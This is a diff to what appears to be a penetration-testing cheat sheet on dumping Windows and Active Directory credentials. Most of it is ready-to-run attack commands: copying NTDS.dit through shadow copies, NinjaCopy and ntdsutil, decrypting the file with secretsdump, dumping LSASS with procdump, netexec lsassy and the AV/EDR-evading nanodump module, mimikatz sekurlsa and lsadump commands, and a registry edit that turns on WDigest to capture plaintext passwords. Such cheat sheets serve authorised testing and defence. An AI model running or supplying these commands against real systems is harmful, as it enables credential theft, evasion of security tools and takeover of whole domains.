@@ -385,12 +385,6 @@ Every user that has logged to a server has its credentials stored in memory: mim
 
 - The hashes can be relayed or cracked.
 
-If **WDigest** authentication is enabled, the password will be plaintext stored in memory:
-
-- Until Windows 7, this authentication was enabled by default. From Windows 8 it has been disabled  but it's still present.
-
-An attacker that controls a compromised server could enable the WDigest authentication and then wait for user to logon in order to dump their plaintext password with mimikatz.
-
 Mimikatz exe would be almost certainly blocked by Windows Defender; by using PowerSploit [Invoke-Mimikatz.ps1](https://github.com/PowerShellMafia/PowerSploit/blob/master/Exfiltration/Invoke-Mimikatz.ps1) it's possible to execute mimikatz into memory, helping with bypassing Defender and Real Time Monitoring.
 
 - Invoke-Mimikatz reflectively loads Mimikatz in memory using PowerShell. Can be used for any functionality provided with Mimikatz without writing anything to disk.
@@ -454,12 +448,13 @@ lsadump::sam /patch
 
 ### Dumping Credentials - NTDS
 
-Exfiltrate NTDS.dit and SYSTEM and SECURITY (optionally) registry hives (needed to decrypt the NTDS.dit) with `vssadmin`:
+**Using Shadow Volume**
+
+Exfiltrate `NTDS.dit` and `SYSTEM` and `SECURITY` (optionally) registry hives (needed to decrypt the `NTDS.dit`) with `vssadmin`:
 
 ```shell
 # Create shadow copy volume
 vssadmin create shadow /for=C:
-
 # Or
 wmic shadowcopy call create Volume=C:\
 
@@ -473,9 +468,11 @@ copy <shadow copy name>\Windows\System32\config\SYSTEM C:\Windows\Temp\system.sa
 vssadmin delete shadows /shadow=<shadow copy id>
 ```
 
-Note: using cmd instead of PowerShell *might* work better (I've experienced some issues with PS).
+**Note**: using `cmd` instead of `PowerShell` *might* work better - I've experienced some issues with PS.
 
-xfiltrate NTDS.dit and SYSTEM and SECURITY (optionally) registry hives (needed to decrypt the NTDS.dit) with [Invoke-NinjaCopy.ps1](https://github.com/PowerShellMafia/PowerSploit/blob/master/Exfiltration/Invoke-NinjaCopy.ps1) (stealthier than `vssadmin`):
+**Using NinjaCopy**
+
+Exfiltrate `NTDS.dit` and `SYSTEM` and `SECURITY` (optionally) registry hives (needed to decrypt the NTDS.dit) with [Invoke-NinjaCopy.ps1](https://github.com/PowerShellMafia/PowerSploit/blob/master/Exfiltration/Invoke-NinjaCopy.ps1) (stealthier than `vssadmin`):
 
 ```powershell
 Invoke-NinjaCopy -Path "C:\Windows\NTDS\NTDS.dit" -LocalDestination "C:\Windows\Temp\ntds.dit.save"
@@ -488,11 +485,15 @@ If the "AmbiguousMatchException" is raised, try to patch the `Invoke-NinjaCopy.p
 - Change the following line (910):   `$GetProcAddress = $UnsafeNativeMethods.GetMethod('GetProcAddress')`
 - To: `$GetProcAddress = $UnsafeNativeMethods.GetMethod('GetProcAddress', [reflection.bindingflags] "Public,Static", $null, [System.Reflection.CallingConventions]::Any, @((New-Object System.Runtime.InteropServices.HandleRef).GetType(), [string]), $null);`
 
-Extract the NTDS.dit and the SYSTEM registry hive with `ntdsutil`:
+**Using ntdsutil**
+
+Extract the `NTDS.dit` and the `SYSTEM` registry hive with `ntdsutil`:
 
 ```shell
 ntdsutil.exe 'ac i ntds' 'ifm' 'create full c:\temp' q q
 ```
+
+**Decryption**
 
 Parse and decrypt NTDS.dit with Impacket's `secretsdump`:
 
@@ -500,8 +501,8 @@ Parse and decrypt NTDS.dit with Impacket's `secretsdump`:
 secretsdump -ntds ntds.dit.save -system system.save [-security security.save] LOCAL
 ```
 
-**Note 1**: for large NTDS.dit consider using [gosecretsdump](https://github.com/c-sto/gosecretsdump) (faster).
-**Note 2**: having the SECURITY registry hive allows to obtain the machine account NTLM hash. 
+- **Note 1**: for large NTDS.dit consider using [gosecretsdump](https://github.com/c-sto/gosecretsdump) (faster).
+- **Note 2**: having the SECURITY registry hive allows to obtain the machine account NTLM hash. 
 
 Convert NTDS.dit to sqlite database:
 
@@ -513,32 +514,47 @@ ntdsdotsqlite ntds.dit.save -o ntds.sqlite
 ntdsdotsqlite ntds.dit.save -o ntds.sqlite --system system.save
 ```
 
-### Dumping Credentials - LSASS
+### Dumping Credentials - LSA/LSASS
 
-Dump lsass process from memory (GUI):
-
-1. Open Task Manager
-2. Right click on lsass.exe
-3. Create dump file
-
-Dump lsass process from memory using ProcDump from SysInternals Suit:
-
-```shell
-procdump.exe -accepteula -ma lsass.exe <output path>
-```
-
-Dump lsass with `netexec`:
+Dump LSA secrets from registry hives (`SECURITY` + `SYSTEM`)  with `netexec`:
 
 ```shell
 # Using netexec
 nxc smb <target(s) - CIDR> -u <account username> -p <account password> -d <domain> --lsa
 ```
 
-Try dumping credentials from LSA (lsass.exe) process with `mimikatz`:
+Try dumping LSA secrets from registry hives with `mimikatz`:
 
 ```shell
 lsadump::lsa /patch
 ```
+
+Dump LSASS process from memory (GUI):
+
+1. Open Task Manager
+2. Right click on `lsass.exe`
+3. Create dump file
+
+Dump LSASS process from memory using ProcDump from SysInternals Suit:
+
+```shell
+procdump.exe -accepteula -ma lsass.exe <output path>
+```
+
+Dump LSASS process using `netexec`:
+
+```shell
+# Using lsassy module
+nxc smb <target> -u <user> -p '<password>' [--local-auth] -M lsassy
+
+# Using nanodump module
+nxc smb <target> -u <user> -p '<password>' [--local-auth] -M nanodump
+```
+
+- `--local-auth` required when using a local admin instead of a domain admin.
+-  `nanodump` is designed to evade common AV/EDR solutions using indirect syscalls and memory manipulation rather than a classic full minidump file.
+- `lsassy` dumps also Kerberos tickets, `nanodump` just hashes/passwords.
+
 
 ### Dumping Credentials - Secrets
 
@@ -548,7 +564,7 @@ Dump all available credentials with impacket's `secretdump.py` script:
 secretdump.py [[domain/]username[:password]@]<targetName or address>
 ```
 
-Dumping secrets from registry hive with mimikatz:
+Dumping secrets from registry hive with `mimikatz`:
 
 ```shell
 # Must return "Privilege '20' OK" 
@@ -556,7 +572,7 @@ privilege::debug
 lsadump::secrets
 ```
 
-Dumping credentials with mimikatz:
+Dumping credentials with `mimikatz`:
 
 ```shell
 # Must return "Privilege '20' OK" 
@@ -567,17 +583,39 @@ sekurlsa::logonpasswords
 
 ### Dumping Credentials - WDigest
 
-Enable WDigest authentication on a compromised server:
+If **WDigest** authentication is enabled, the password will be plaintext stored in memory:
+
+- Until Windows 7, this authentication method was enabled by default. From Windows 8 it has been disabled  but it's still present.
+
+An attacker that controls a compromised server could enable the WDigest authentication and then wait for user to logon in order to dump their plaintext password with `mimikatz`.
+
+- At least local administrator privileges are required
+
+Enable WDigest authentication on a compromised server directly on the register:
 
 ```shell
 reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /d 1
 ```
 
-Dump Wdigest passwords:
+- Set to `0` to disable
+
+Enable/Disable WDigest authentication using `netexec`:
+
+```shell
+# Enable
+nxc smb <target> -u <user> -p <password> -M wdigest -o ACTION=enable
+
+# Disable
+nxc smb <target> -u <user> -p <password> -M wdigest -o ACTION=disable
+```
+
+Dump WDigest passwords using `mimikatz`:
 
 ```shell
 sekurlsa::wdigest
 ```
+
+Alternatively, dump the LSASS process in order to access WDigest passwords.
 
 ### Dumping Credentials - DCSync
 
